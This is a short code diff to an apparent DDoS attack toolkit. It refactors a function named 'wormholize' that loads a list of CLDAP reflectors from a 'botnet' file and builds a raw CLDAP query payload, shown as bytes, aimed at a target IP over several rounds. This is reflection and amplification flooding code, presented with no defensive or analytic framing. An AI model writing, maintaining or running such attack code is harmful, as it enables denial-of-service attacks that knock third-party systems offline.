@@ -26,13 +26,9 @@ cldap_file = "botnet/cldap.txt"
 def wormholize(ip, rounds):
     n=0
     try:
-        from core._botnet import load_botnet_file, warn_placeholders
-        reflectors, _empty, _all_placeholder = load_botnet_file(cldap_file)
-        if _empty:
-            print("[Error] [AI] [WORMHOLE] botnet/cldap.txt is empty -> [Aborting!]")
-            return
-        if _all_placeholder:
-            warn_placeholders("WORMHOLE", cldap_file, kind="cldap")
+        from core._botnet import roster_for
+        reflectors, _usable = roster_for("WORMHOLE", cldap_file, kind="cldap")
+        if not _usable:
             return
         payload = (b'\x30\x84\x00\x00\x00\x2d\x02\x01\x01\x63\x84\x00\x00\x00\x24'
                    b'\x04\x00\x0a\x01\x00\x0a\x01\x00\x02\x01\x00\x02\x01\x00\x01'
